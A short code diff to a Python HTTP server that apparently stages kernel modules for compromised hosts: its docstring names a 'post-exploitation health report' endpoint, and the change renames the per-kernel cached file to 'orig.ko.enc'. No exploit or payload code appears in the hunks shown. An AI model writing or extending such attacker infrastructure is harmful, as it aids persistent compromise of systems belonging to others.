@@ -9,7 +9,7 @@ Endpoints:
   POST /report     — post-exploitation health report
 
 Auth: X-Token header, compared constant-time against TOKEN env var.
-Cache layout: ./cache/<kernel_ver>/blob.bin  (+ meta.json)
+Cache layout: ./cache/<kernel_ver>/orig.ko.enc  (+ meta.json)
 Operator log: ./ops.log (+ optional WEBHOOK_URL env -> JSON POST)
 """
 import base64
@@ -128,7 +128,7 @@ class Handler(BaseHTTPRequestHandler):
             info = json.loads(self._body() or b"{}")
             kver = info.get("kernel", "")
             cd = cache_dir(kver)
-            hit = os.path.exists(os.path.join(cd, "blob.bin"))
+            hit = os.path.exists(os.path.join(cd, "orig.ko.enc"))
             strategy = "cached-blob" if hit else "build-then-upload"
             log_op("hello", {"info": info, "strategy": strategy})
             return self._send(200, {"strategy": strategy, "kernel": kver})
